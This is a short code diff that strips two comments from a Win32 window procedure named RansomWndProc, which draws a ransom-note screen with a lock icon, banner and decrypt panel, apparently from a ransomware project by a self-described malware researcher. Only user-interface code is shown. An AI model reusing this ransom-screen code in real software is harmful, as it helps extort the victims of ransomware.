@@ -34,7 +34,6 @@ LRESULT CALLBACK RansomWndProc(HWND hWnd, UINT msg, WPARAM wParam, LPARAM lParam
             WS_CHILD | WS_VISIBLE,
             0, 0, 860, 170, hWnd, (HMENU)IDC_BANNER_BG, hInst, NULL);
 
-        // This is for Lock icon imoji
         CreateWindowExW(0, L"STATIC", L"\U0001F512",
             WS_CHILD | WS_VISIBLE,
             30, 20, 60, 50, hWnd, NULL, hInst, NULL);
@@ -106,8 +105,6 @@ LRESULT CALLBACK RansomWndProc(HWND hWnd, UINT msg, WPARAM wParam, LPARAM lParam
             L"Cybersec Engineer  |  Hacker  |  Malware Researcher",
             WS_CHILD | WS_VISIBLE,
             50, 423, 500, 20, hWnd, NULL, hInst, NULL);
-
-        // DECRYPT SECTION (30,460 – 830,590)  
 
         /* Decrypt panel background */
         CreateWindowExW(0, L"STATIC", L"DECRYPT_PANEL",
